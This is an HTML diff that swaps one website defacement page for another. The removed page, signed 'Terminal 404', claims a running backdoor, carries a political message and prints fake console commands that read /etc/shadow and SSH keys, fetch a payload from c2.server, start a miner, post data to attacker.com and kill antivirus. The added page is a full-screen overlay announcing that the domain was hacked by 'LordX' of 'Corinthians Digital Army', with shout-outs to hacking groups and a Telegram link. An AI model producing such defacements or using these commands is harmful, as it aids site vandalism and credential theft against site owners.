@@ -1,267 +1,100 @@
-<div style="position:relative;width:100%;min-height:100vh;background:linear-gradient(135deg,#000 0%,#0a0a0a 100%);display:flex;justify-content:center;align-items:center;margin:0;padding:0;overflow:visible">
 
-    <div style="position:fixed;top:0;left:0;width:100%;height:100%;background:repeating-linear-gradient(0deg,rgba(0,0,0,0.15) 0px,rgba(0,0,0,0.15) 1px,transparent 1px,transparent 2px);pointer-events:none;z-index:2;animation:flicker 0.15s infinite"></div>
+<style>
+  html, body {
+    margin: 0 !important;
+    padding: 0 !important;
+    height: 100% !important;
+    overflow: hidden !important;
+    background: #000 !important;
+    scrollbar-width: none !important;
+  }
+</style>
 
-    <style>
-        @keyframes flicker {
-            0%, 100% { opacity: 1; }
-            50% { opacity: 0.97; }
-        }
+<div id="pwn" style="
+  position: fixed !important;
+  inset: 0 !important;
+  width: 100% !important;
+  height: 100vh !important;
+  height: 100dvh !important;
+  margin: 0 !important;
+  padding: clamp(10px, 2vmin, 30px) !important;
+  box-sizing: border-box !important;
+  background: #000 !important;
+  z-index: 2147483647 !important;
+  display: flex !important;
+  flex-direction: column !important;
+  justify-content: center !important;
+  align-items: center !important;
+  text-align: center !important;
+  overflow: hidden !important;
+  font-family: Arial, Helvetica, sans-serif !important;
+  color: #fff !important;
+">
 
-        @keyframes fadeInDown {
-            from {
-                opacity: 0;
-                transform: translateY(-20px);
-            }
-            to {
-                opacity: 1;
-                transform: translateY(0);
-            }
-        }
+  <div style="
+    width: 100% !important;
+    max-width: 1100px !important;
+    flex: 1 1 auto !important;
+    min-height: 0 !important;
+    display: flex !important;
+    flex-direction: column !important;
+    justify-content: center !important;
+    align-items: center !important;
+    gap: clamp(4px, 1.4vmin, 16px) !important;
+    margin: auto !important;
+  ">
 
-        @keyframes fadeInUp {
-            from {
-                opacity: 0;
-                transform: translateY(20px);
-            }
-            to {
-                opacity: 1;
-                transform: translateY(0);
-            }
-        }
-
-        @keyframes fadeIn {
-            from { opacity: 0; }
-            to { opacity: 1; }
-        }
-
-        @keyframes expandLine {
-            from {
-                width: 0;
-                opacity: 0;
-            }
-            to {
-                width: 200px;
-                opacity: 1;
-            }
-        }
-
-        @keyframes glitch-1 {
-            0% { transform: translate(-2px, -2px); }
-            50% { transform: translate(2px, 2px); }
-            100% { transform: translate(-2px, -2px); }
-        }
-
-        @keyframes glitch-2 {
-            0% { transform: translate(2px, 2px); }
-            50% { transform: translate(-2px, -2px); }
-            100% { transform: translate(2px, 2px); }
-        }
-
-        @keyframes expandWidth {
-            from {
-                width: 0;
-                opacity: 0;
-            }
-            to {
-                width: 100%;
-                opacity: 1;
-            }
-        }
-
-        @keyframes cursorBlink {
-            0%, 100% { opacity: 1; box-shadow: 0 0 10px rgba(255, 50, 50, 0.5); }
-            50% { opacity: 0.3; box-shadow: 0 0 5px rgba(255, 50, 50, 0.2); }
-        }
-
-        @keyframes shimmer {
-            0% { transform: translateX(-100%); }
-            100% { transform: translateX(100%); }
-        }
-
-        .glitch-text {
-            position: relative;
-            display: inline-block;
-        }
-
-        .glitch-text::before,
-        .glitch-text::after {
-            content: attr(data-text);
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-        }
-
-        .glitch-text::before {
-            animation: glitch-1 0.3s infinite;
-            color: #ff0000;
-            z-index: -1;
-        }
-
-        .glitch-text::after {
-            animation: glitch-2 0.3s infinite;
-            color: #00ff00;
-            z-index: -2;
-        }
-    </style>
-
-    <div style="width:95%;max-width:1400px;position:relative;z-index:3;display:grid;grid-template-columns:1fr 1fr;gap:60px;align-items:center;pointer-events:auto">
-
-        <div style="text-align:left;display:flex;flex-direction:column;justify-content:center">
-
-            <div style="font-size:clamp(2rem,8vw,4.5rem);font-weight:bold;margin:20px 0;letter-spacing:4px;text-transform:uppercase;line-height:1.1;min-height:100px;display:flex;align-items:center;justify-content:flex-start">
-                <div style="opacity:0;animation:fadeInDown 0.8s ease-out forwards">
-                    <span class="glitch-text" data-text="Hackeado pelo Terminal 404" style="color:#fff">Hackeado pelo Terminal 404</span>
-                </div>
-            </div>
-
-            <div style="width:200px;height:2px;background:linear-gradient(90deg,transparent,#fff,transparent);margin:30px 0;opacity:0;animation:expandLine 0.6s ease-out 0.6s forwards"></div>
-
-            <div style="font-size:clamp(2rem,8vw,4.5rem);font-weight:bold;margin:20px 0;letter-spacing:4px;text-transform:uppercase;line-height:1.1;min-height:100px;display:flex;align-items:center;justify-content:flex-start">
-                <div style="opacity:0;animation:fadeInDown 0.8s ease-out 0.6s forwards">
-                    <span class="glitch-text" data-text="segurança = 0" style="color:#fff">segurança = 0</span>
-                </div>
-            </div>
-
-            <div style="font-size:clamp(1.2rem,4vw,2.2rem);font-weight:normal;margin:30px 0;line-height:1.4;opacity:0;animation:fadeInUp 0.8s ease-out 1.2s forwards;position:relative;color:#fff">
-                Esse sistema foi invadido pelo Terminal 404
-                <div style="position:absolute;bottom:-5px;left:0;height:2px;background:linear-gradient(90deg,transparent,#ff3333,transparent);animation:expandWidth 0.8s ease-out 1.2s forwards;width:0"></div>
-            </div>
-
-            <div style="font-size:clamp(1rem,3vw,1.4rem);margin:20px 0;min-height:60px;display:flex;align-items:center;justify-content:flex-start;color:#555;padding:15px;background:rgba(0,0,0,0.3);border-left:3px solid rgba(255,50,50,0.5);position:relative;opacity:0;animation:fadeIn 0.5s ease-out 1.6s forwards">
-                <span id="typing-content" style="display:inline;letter-spacing:1px"></span>
-                <span style="display:inline-block;width:2px;height:1em;background:linear-gradient(180deg,#ff3333,#666);margin-left:3px;animation:cursorBlink 0.7s infinite;vertical-align:text-bottom;box-shadow:0 0 10px rgba(255,50,50,0.5)"></span>
-            </div>
-
-            <div id="details-content" style="font-size:clamp(0.9rem,2.5vw,1.1rem);line-height:1.8;margin:30px 0;color:#777;opacity:0;animation:fadeInUp 0.8s ease-out 2s forwards;text-align:justify;padding:20px;background:rgba(255,0,0,0.02);border-radius:3px;border-left:4px solid rgba(255,50,50,0.3);position:relative;overflow:hidden">
-                <div style="position:absolute;top:0;left:0;width:100%;height:100%;background:linear-gradient(90deg,transparent,rgba(255,50,50,0.05),transparent);animation:shimmer 3s infinite;pointer-events:none"></div>
-            </div>
-
-        </div>
-
-        <div style="display:flex;justify-content:center;align-items:center">
-            <div style="opacity:0;animation:fadeIn 0.8s ease-out 1.2s forwards;position:relative;display:flex;justify-content:center;align-items:center;width:100%">
-                <img src="https://img.wattpad.com/7eae8825005945ac6f41233c6b957eaea6a7ebe6/68747470733a2f2f73332e616d617a6f6e6177732e636f6d2f776174747061642d6d656469612d736572766963652f53746f7279496d6167652f3554494530414b563464353938413d3d2d3539372e313464653131313366323233663232333138323735303237333235312e676966" alt="Invasão de Sistema" loading="lazy" style="max-width:1500%;max-height:600px;width:auto;height:auto;display:block;object-fit:contain">
-            </div>
-        </div>
-
+    <div style="font-size:clamp(0.7rem,3vmin,2rem);font-weight:bold;color:#fff;letter-spacing:clamp(2px,1vmin,8px);line-height:1">
+      ★★★★★★★★★★
     </div>
 
-    <div style="position:fixed;bottom:0;left:0;width:100%;height:20px;background:#111;border-top:1px solid #333;display:flex;align-items:center;padding:0 15px;font-size:0.75rem;color:#666;font-family:'Courier New',monospace;z-index:4;pointer-events:none">
-        <span>Backdoor rodando</span>
-        <span style="margin-left:20px">192.168.0.1</span>
-        <span style="margin-left:20px">Monitorando</span>
-        <span id="time-display" style="margin-left:auto">--:--:--</span>
+    <div style="font-size:clamp(0.85rem,3.6vmin,1.8rem);font-weight:bold;color:#fff;line-height:1.15">
+      esse dominio foi invadido por
     </div>
 
-    <script>
-        const typingContent = document.getElementById('typing-content');
-        const detailsContent = document.getElementById('details-content');
-        
-        const typingText = 'Rodando Backdoor...';
-        const detailsText = 'Existe uma pergunta que nenhum partido deveria conseguir silenciar: QUEM VIGIA QUEM ESTÁ NO PODER? Lula pode negar acusações. O PT pode defender seu legado. A oposição pode levantar suspeitas. Mas nenhum discurso substitui documentos. Nenhuma bandeira substitui provas. Nenhum político deveria estar acima da lei. O Brasil não precisa de arquivos secretos. Precisa de informações acessíveis, investigações independentes e consequências quando crimes são comprovados. O maior risco para uma democracia não é investigar um político. É deixar de investigar porque o político pertence ao lado certo.';
+    <div style="font-size:clamp(2rem,12vmin,6rem);font-weight:bold;color:red;text-transform:uppercase;letter-spacing:clamp(1px,0.8vmin,5px);line-height:0.95">
+      LordX
+    </div>
 
-        let charIndex = 0;
-        let detailIndex = 0;
+    <img
+      style="
+        display: block !important;
+        width: 90% !important;
+        height: auto !important;
+        max-width: 300px !important;
+        max-height: 65vmin !important;
+        object-fit: contain !important;
+        flex-shrink: 0 !important;
+      "
+      src="https://i.pinimg.com/736x/20/1e/d9/201ed959f42b84c16993ee3dbc09a900.jpg"
+      alt=""
+    />
 
-        function typeText() {
-            if (charIndex < typingText.length) {
-                typingContent.textContent += typingText[charIndex];
-                charIndex++;
-                setTimeout(typeText, 50);
-            } else {
-                setTimeout(() => {
-                    typeDetails();
-                }, 500);
-            }
-        }
+    <div style="font-size:clamp(1rem,4.6vmin,3rem);font-weight:bold;color:#fff;line-height:1.2;max-width:95%">
+      Garotas, voces são muito <span style="color:red">Fodas</span>
+    </div>
 
-        function typeDetails() {
-            if (detailIndex < detailsText.length) {
-                detailsContent.textContent += detailsText[detailIndex];
-                detailIndex++;
-                setTimeout(typeDetails, 30);
-            }
-        }
+    <div style="font-size:clamp(0.8rem,2.8vmin,1.5rem);color:#fff;line-height:1.35;max-width:95%">
+      Corinthians é sempre Corinthians, independente se é feminino ou masculino
+    </div>
 
-        setTimeout(typeText, 1600);
+    <div style="font-size:clamp(0.8rem,2.8vmin,1.5rem);color:#fd0202;line-height:1.35;max-width:95%">
+      Corinthians Digital Army
+    </div>
 
-        function updateTime() {
-            const now = new Date();
-            const time = now.toLocaleTimeString('pt-BR');
-            document.getElementById('time-display').textContent = time;
-        }
+    <p style="font-size:clamp(0.7rem,2.3vmin,1.1rem);color:#fff;font-weight:normal;line-height:1.4;max-width:95%;margin:0">
+      um salve: Killerbyte, binario, PalachSec, Sniff, COBRAKI, Lost32x, Terminal 404, 404Crew Cyber Team, X-Ploit, AnonX, Walter, CYBERGU1LD, CyberPunk, Magnata, Kira, GhostKernel
+    </p>
 
-        updateTime();
-        setInterval(updateTime, 1000);
+    <p style="font-size:clamp(0.75rem,2.5vmin,1.2rem);color:#fff;font-weight:bold;line-height:1.4;max-width:95%;margin:clamp(6px,1.5vmin,14px) 0 0 0">
+      Segue aí:
+      <a
+        href="https://t.me/corinthiansdigitalarmy"
+        target="_blank"
+        rel="noopener noreferrer"
+        style="color:#fd0202;font-weight:bold;text-decoration:underline;word-break:break-all"
+      >https://t.me/corinthiansdigitalarmy</a>
+    </p>
 
-        setInterval(() => {
-            if (Math.random() > 0.7) {
-                const intensity = Math.random() > 0.5 ? 'contrast(0.8) brightness(1.2)' : 'contrast(1.1) brightness(0.9)';
-                document.body.style.filter = intensity;
-                setTimeout(() => {
-                    document.body.style.filter = 'contrast(1)';
-                }, 150);
-            }
-        }, 1500);
-
-        const messages = [
-            'root@system:~# cat /etc/shadow',
-            'root@system:~# grep -r "password" /',
-            'root@system:~# ls -la ~/.ssh/',
-            'root@system:~# wget http://c2.server/payload',
-            'root@system:~# chmod +x /tmp/miner.sh',
-            'root@system:~# nohup /tmp/miner.sh &',
-            'root@system:~# curl -X POST http://attacker.com/exfil?data=...',
-            'root@system:~# pkill -f antivirus.bin'
-        ];
-
-        let msgIndex = 0;
-        function simulateConsole() {
-            if (msgIndex < messages.length) {
-                console.log('%c' + messages[msgIndex], 'color: #ff3333; font-weight: bold; font-family: monospace;');
-                msgIndex++;
-                setTimeout(simulateConsole, 2000);
-            }
-        }
-
-        setTimeout(() => {
-            simulateConsole();
-        }, 3000);
-
-        setInterval(() => {
-            if (Math.random() > 0.85) {
-                const overlay = document.createElement('div');
-                overlay.style.cssText = `
-                    position: fixed;
-                    top: 0;
-                    left: 0;
-                    width: 100%;
-                    height: 100%;
-                    background: rgba(255, 0, 0, 0.05);
-                    pointer-events: none;
-                    z-index: 3;
-                `;
-                document.body.appendChild(overlay);
-                setTimeout(() => {
-                    overlay.remove();
-                }, 100);
-            }
-        }, 3000);
-
-        setInterval(() => {
-            if (Math.random() > 0.9) {
-                const statusBar = document.querySelector('[style*="position:fixed;bottom:0"]');
-                if (statusBar) {
-                    statusBar.style.backgroundColor = 'rgba(255, 0, 0, 0.1)';
-                    setTimeout(() => {
-                        statusBar.style.backgroundColor = '#111';
-                    }, 300);
-                }
-            }
-        }, 4000);
-    </script>
-
+  </div>
 </div>
